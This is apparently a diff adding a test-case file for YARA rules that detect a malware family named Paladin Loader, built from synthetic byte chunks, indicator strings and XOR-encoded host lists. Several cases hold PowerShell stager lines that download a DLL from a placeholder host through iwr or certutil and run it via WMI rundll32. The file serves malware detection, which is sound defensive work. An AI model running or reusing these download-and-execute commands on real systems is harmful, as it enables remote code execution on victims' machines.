@@ -1,0 +1,198 @@
+# Paladin Loader rules. Synthetic files hold only the bytes each rule reads; nothing here is taken from a sample.
+# The Go agent cases pin both branches of the condition and their thresholds; the watchdog cases pin the XOR key range.
+rules: paladin-loader-nemesiis.yar
+cases:
+  - name: Go agent with a renamed module, eight protocol and override strings only
+    expect: [CYFAR_MALWARE_Paladin_Loader_Go_Agent]
+    chunks:
+      - {hex: "4d 5a"}
+      - {fill: "00", count: 58}
+      - {hex: "40 00 00 00 50 45 00 00"}
+      - {hex: "00"}
+      - "contract returned empty address"
+      - {hex: "00"}
+      - "enrollment_rejected"
+      - {hex: "00"}
+      - "enrollment_pending"
+      - {hex: "00"}
+      - "geo_blocked"
+      - {hex: "00"}
+      - "SL_BLOCKCHAIN_RPC"
+      - {hex: "00"}
+      - "SL_BLOCKCHAIN_CONTRACT"
+      - {hex: "00"}
+      - "SL_DISCOVERY"
+      - {hex: "00"}
+      - "/api/proxy/agent-bin"
+  - name: Go agent with seven protocol strings and no package paths stays quiet
+    expect: []
+    chunks:
+      - {hex: "4d 5a"}
+      - {fill: "00", count: 58}
+      - {hex: "40 00 00 00 50 45 00 00"}
+      - {hex: "00"}
+      - "contract returned empty address"
+      - {hex: "00"}
+      - "enrollment_rejected"
+      - {hex: "00"}
+      - "enrollment_pending"
+      - {hex: "00"}
+      - "geo_blocked"
+      - {hex: "00"}
+      - "SL_BLOCKCHAIN_RPC"
+      - {hex: "00"}
+      - "SL_BLOCKCHAIN_CONTRACT"
+      - {hex: "00"}
+      - "SL_DISCOVERY"
+  - name: Go agent with four runtimesvc packages and three protocol strings
+    expect: [CYFAR_MALWARE_Paladin_Loader_Go_Agent]
+    chunks:
+      - {hex: "4d 5a"}
+      - {fill: "00", count: 58}
+      - {hex: "40 00 00 00 50 45 00 00"}
+      - {hex: "00"}
+      - "runtimesvc/internal/blockchain.(*Resolver).FetchPanelAddress"
+      - {hex: "00"}
+      - "runtimesvc/internal/comms.(*WSClient).Connect"
+      - {hex: "00"}
+      - "runtimesvc/internal/watchdog.Install"
+      - {hex: "00"}
+      - "runtimesvc/internal/vpn.WriteConfig"
+      - {hex: "00"}
+      - "contract returned empty address"
+      - {hex: "00"}
+      - "enrollment_rejected"
+      - {hex: "00"}
+      - "enrollment_pending"
+  - name: four runtimesvc packages with only two protocol strings stay quiet
+    expect: []
+    chunks:
+      - {hex: "4d 5a"}
+      - {fill: "00", count: 58}
+      - {hex: "40 00 00 00 50 45 00 00"}
+      - {hex: "00"}
+      - "runtimesvc/internal/blockchain.(*Resolver).FetchPanelAddress"
+      - {hex: "00"}
+      - "runtimesvc/internal/comms.(*WSClient).Connect"
+      - {hex: "00"}
+      - "runtimesvc/internal/watchdog.Install"
+      - {hex: "00"}
+      - "runtimesvc/internal/vpn.WriteConfig"
+      - {hex: "00"}
+      - "contract returned empty address"
+      - {hex: "00"}
+      - "enrollment_rejected"
+  - name: protocol strings without a PE header stay quiet
+    expect: []
+    chunks:
+      - {hex: "4d 5a"}
+      - {fill: "00", count: 58}
+      - {hex: "40 00 00 00 00 00 00 00"}
+      - {hex: "00"}
+      - "contract returned empty address"
+      - {hex: "00"}
+      - "enrollment_rejected"
+      - {hex: "00"}
+      - "enrollment_pending"
+      - {hex: "00"}
+      - "geo_blocked"
+      - {hex: "00"}
+      - "SL_BLOCKCHAIN_RPC"
+      - {hex: "00"}
+      - "SL_BLOCKCHAIN_CONTRACT"
+      - {hex: "00"}
+      - "SL_DISCOVERY"
+      - {hex: "00"}
+      - "/api/proxy/agent-bin"
+  - name: Go PE that builds panelAddress() from two 8-byte immediates and calls eth_call
+    expect: [CYFAR_MALWARE_Paladin_Loader_Contract_Lookup]
+    chunks:
+      - {hex: "4d 5a 90 00"}
+      - {hex: "ff 20"}
+      - "Go build ID: \"abc/def\""
+      - {hex: "48 ba 70 61 6e 65 6c 41 64 64 48 89 54 24 20 48 ba 64 64 72 65 73 73 28 29"}
+      - {hex: "00"}
+      - "eth_call"
+  - name: Go PE with panelAddress() only as plain text (no immediates) stays quiet
+    expect: []
+    chunks:
+      - {hex: "4d 5a 90 00"}
+      - {hex: "ff 20"}
+      - "Go build ID: \"abc/def\""
+      - {hex: "00"}
+      - "panelAddress()"
+      - {hex: "00"}
+      - "eth_call"
+  - name: watchdog log strings with the host list XORed under 0x5A
+    expect: [CYFAR_MALWARE_Paladin_Loader_Watchdog_DLL]
+    chunks:
+      - {hex: "4d 5a 90 00"}
+      - {hex: "00"}
+      - "launcher host -> park"
+      - {hex: "00"}
+      - "park failed -> running loop in launcher"
+      - {hex: "00"}
+      - "hosted -> loop stays"
+      - {hex: "5a 29 33 32 35 29 2e 74 3f 22 3f 5a 5a 3f 22 2a 36 35 28 3f 28 74 3f 22 3f 5a"}
+  - name: watchdog export names with the host list XORed under another key (0x11)
+    expect: [CYFAR_MALWARE_Paladin_Loader_Watchdog_DLL]
+    chunks:
+      - {hex: "4d 5a 90 00"}
+      - {hex: "00"}
+      - "SL_WD_DEBUG"
+      - {hex: "00"}
+      - "WdKick"
+      - {hex: "00"}
+      - "WdResume"
+      - {hex: "11 63 74 76 62 67 63 22 23 3f 74 69 74 11 11 74 69 61 7d 7e 63 74 63 3f 74 69 74 11"}
+  - name: watchdog log strings with plain host names (no XOR) stay quiet
+    expect: []
+    chunks:
+      - {hex: "4d 5a 90 00"}
+      - {hex: "00"}
+      - "launcher host -> park"
+      - {hex: "00"}
+      - "park failed -> running loop in launcher"
+      - {hex: "00"}
+      - "hosted -> loop stays"
+      - {hex: "00"}
+      - "sihost.exe"
+      - {hex: "00"}
+      - "explorer.exe"
+  - name: exact VaultConnect build ID with its install INI
+    expect: [CYFAR_MALWARE_Paladin_Loader_VaultConnect_Build]
+    chunks:
+      - {hex: "4d 5a 90 00"}
+      - {hex: "00"}
+      - "build=e00127860c1142e420388eb8"
+      - {hex: "00"}
+      - "name=VaultConnectVPNClient"
+  - name: VaultConnect build ID alone stays quiet
+    expect: []
+    chunks:
+      - {hex: "4d 5a 90 00"}
+      - {hex: "00"}
+      - "e00127860c1142e420388eb8"
+  - name: stager that downloads a DLL from another host and starts its Start export through WMI
+    expect: [CYFAR_MALWARE_Paladin_Loader_Stager_Script]
+    content: |
+      $u = 'http://cdn.example.invalid/x.dll'
+      $o = Join-Path $env:ProgramData 'x.dll'
+      try { iwr $u -o a -UseBasicParsing; mv a $o -Force } catch { }
+      if (-not (Test-Path $o)) { certutil -urlcache -split -f $u $o }
+      ([wmiclass]'Win32_Process').Create("rundll32 $o,Start")
+  - name: the same stager saved as UTF-16LE
+    expect: [CYFAR_MALWARE_Paladin_Loader_Stager_Script]
+    encoding: utf-16le
+    content: |
+      Invoke-WebRequest http://cdn.example.invalid/x.dll -OutFile C:\ProgramData\x.dll
+      Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine='rundll32 C:\ProgramData\x.dll,Start'}
+  - name: installer script that downloads and runs an EXE with Start-Process
+    expect: []
+    content: |
+      iwr https://downloads.example.invalid/setup.exe -OutFile $env:TEMP\setup.exe
+      Start-Process $env:TEMP\setup.exe -ArgumentList '/S' -Wait
+  - name: WMI rundll32 launch with no download
+    expect: []
+    content: |
+      ([wmiclass]'Win32_Process').Create("rundll32 C:\Windows\System32\shell32.dll,Control_RunDLL")
